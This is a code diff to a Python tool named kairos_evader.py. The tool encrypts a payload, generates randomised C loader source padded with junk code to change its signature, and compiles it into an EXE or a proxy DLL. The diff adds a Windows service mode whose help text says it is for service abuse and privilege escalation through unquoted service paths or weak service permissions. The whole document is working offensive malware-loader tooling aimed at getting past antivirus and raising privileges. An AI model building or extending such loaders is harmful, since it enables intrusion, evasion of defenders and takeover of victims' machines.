@@ -9,6 +9,7 @@ Usage:
     python3 kairos_evader.py --payload payload.bin --dll comctl32.dll --proxy
     python3 kairos_evader.py --payload payload.bin --exe updater.exe
     python3 kairos_evader.py --payload payload.bin --exe updater.exe --delay 10
+    python3 kairos_evader.py --payload payload.bin --exe Program.exe --service --service-name VulnSvc
 """
 import argparse
 import gzip
@@ -239,7 +240,8 @@ def generate_junk_functions(count=None):
 
 # \u2500\u2500\u2500 C Source Generation \u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500
 
-def generate_source(key: bytes, iv: bytes, fmt: str, delay: int, proxy_c: str = "") -> str:
+def generate_source(key: bytes, iv: bytes, fmt: str, delay: int, proxy_c: str = "",
+                    service: bool = False, service_name: str = "KairosService") -> str:
     """Generate a randomized C loader source."""
     fn_decrypt   = rand_name(12)
     var_enc_size = rand_name(10)
@@ -265,8 +267,10 @@ def generate_source(key: bytes, iv: bytes, fmt: str, delay: int, proxy_c: str = 
     else:
         delay_code = ""
     junk_funcs = generate_junk_functions()
+    service_include = "#include <winsvc.h>" if service else ""
     source = f"""
 #include <windows.h>
+{service_include}
 #include <bcrypt.h>
 #include <string.h>
 #pragma comment(lib, "bcrypt.lib")
@@ -325,7 +329,62 @@ BOOL WINAPI DllMain(HINSTANCE hDll, DWORD dwReason, LPVOID lpReserved) {{
 """
     else:
         var_thread = rand_name(10)
-        source += f"""
+        if service:
+            var_status_handle = rand_name(10)
+            var_status        = rand_name(10)
+            var_stop_event    = rand_name(10)
+            var_handler       = rand_name(10)
+            var_service_main  = rand_name(10)
+            var_table         = rand_name(10)
+            svc_name = service_name.replace("\\", "\\\\").replace('"', '\\"')
+            source += f"""
+SERVICE_STATUS_HANDLE {var_status_handle} = NULL;
+SERVICE_STATUS {var_status} = {{0}};
+HANDLE {var_stop_event} = NULL;
+
+void WINAPI {var_handler}(DWORD dwControl) {{
+    if (dwControl == SERVICE_CONTROL_STOP || dwControl == SERVICE_CONTROL_SHUTDOWN) {{
+        {var_status}.dwCurrentState = SERVICE_STOP_PENDING;
+        SetServiceStatus({var_status_handle}, &{var_status});
+        if ({var_stop_event}) SetEvent({var_stop_event});
+    }}
+}}
+
+void WINAPI {var_service_main}(DWORD argc, LPSTR *argv) {{
+    {var_status_handle} = RegisterServiceCtrlHandlerA("{svc_name}", {var_handler});
+    if (!{var_status_handle}) return;
+    {var_status}.dwServiceType = SERVICE_WIN32_OWN_PROCESS;
+    {var_status}.dwControlsAccepted = SERVICE_ACCEPT_STOP | SERVICE_ACCEPT_SHUTDOWN;
+    {var_status}.dwCurrentState = SERVICE_RUNNING;
+    SetServiceStatus({var_status_handle}, &{var_status});
+    {var_stop_event} = CreateEventA(NULL, TRUE, FALSE, NULL);
+    HANDLE {var_thread} = CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE){fn_decrypt}, NULL, 0, NULL);
+    if ({var_thread}) {{
+        WaitForSingleObject({var_thread}, INFINITE);
+        CloseHandle({var_thread});
+    }}
+    {var_status}.dwCurrentState = SERVICE_STOPPED;
+    SetServiceStatus({var_status_handle}, &{var_status});
+}}
+
+int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {{
+    SERVICE_TABLE_ENTRYA {var_table}[] = {{
+        {{ (LPSTR)"{svc_name}", (LPSERVICE_MAIN_FUNCTIONA){var_service_main} }},
+        {{ NULL, NULL }}
+    }};
+    if (!StartServiceCtrlDispatcherA({var_table})) {{
+        // Not launched by the service control manager - run the payload directly
+        HANDLE {var_thread} = CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE){fn_decrypt}, NULL, 0, NULL);
+        if ({var_thread}) {{
+            WaitForSingleObject({var_thread}, INFINITE);
+            CloseHandle({var_thread});
+        }}
+    }}
+    return 0;
+}}
+"""
+        else:
+            source += f"""
 int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {{
 {generate_junk_lines()}
     HANDLE {var_thread} = CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE){fn_decrypt}, NULL, 0, NULL);
@@ -369,7 +428,8 @@ def encrypt_payload(payload_path: str) -> tuple:
     return encrypted, key, iv
 
 
-def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool):
+def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool,
+          service: bool = False, service_name: str = "KairosService"):
     """Encrypt payload and compile into the specified format."""
     compiler = "x86_64-w64-mingw32-gcc"
     objcopy  = "x86_64-w64-mingw32-objcopy"
@@ -410,7 +470,7 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
 
     # \u2500\u2500\u2500 Encrypt and build \u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500\u2500
     encrypted, key, iv = encrypt_payload(payload_path)
-    source = generate_source(key, iv, fmt, delay, proxy_c)
+    source = generate_source(key, iv, fmt, delay, proxy_c, service, service_name)
 
     with tempfile.TemporaryDirectory() as tmpdir:
         enc_path = os.path.join(tmpdir, "payload.enc")
@@ -461,6 +521,8 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
             compile_cmd.append(asm_path)
 
         compile_cmd.append("-lbcrypt")
+        if service:
+            compile_cmd.append("-ladvapi32")
 
         result = subprocess.run(compile_cmd, capture_output=True, text=True)
 
@@ -477,6 +539,9 @@ def build(payload_path: str, output_path: str, fmt: str, delay: int, proxy: bool
     if proxy_enabled:
         print(f"  [+] Proxy mode: runtime forwarding to System32\\{proxy_dll_name}.dll")
         print(f"  [+] Single DLL deployment \u2014 no _orig.dll needed on target!")
+    if service:
+        print(f"  [+] Service mode: dispatcher registered as \"{service_name}\"")
+        print(f"  [+] Falls back to direct execution when not started by the SCM")
     print(f"  [+] Unique binary \u2014 rebuild anytime for a fresh signature")
 
 
@@ -510,6 +575,18 @@ def main():
         default=False,
         help="Enable DLL proxying \u2014 auto-downloads real DLL and generates runtime forwarding stubs (DLL mode only)"
     )
+    parser.add_argument(
+        "--service",
+        action="store_true",
+        default=False,
+        help="Build the EXE as a Windows service binary (SCM dispatcher + status reporting) for service abuse / privilege escalation (EXE mode only)"
+    )
+    parser.add_argument(
+        "--service-name",
+        metavar="NAME",
+        default="KairosService",
+        help="Service name registered with the SCM when using --service \u2014 set it to the target service for unquoted path or weak service permission abuse (default: KairosService)"
+    )
 
     output = parser.add_mutually_exclusive_group(required=True)
     output.add_argument(
@@ -532,12 +609,16 @@ def main():
         print("  [!] --proxy requires pefile. Install with: pip install pefile")
         sys.exit(1)
 
+    if args.service and args.dll:
+        print("  [!] --service is only supported with --exe")
+        sys.exit(1)
+
     check_tools()
 
     if args.dll:
         build(args.payload, args.dll, "dll", args.delay, args.proxy)
     else:
-        build(args.payload, args.exe, "exe", args.delay, args.proxy)
+        build(args.payload, args.exe, "exe", args.delay, args.proxy, args.service, args.service_name)
 
     print()
 
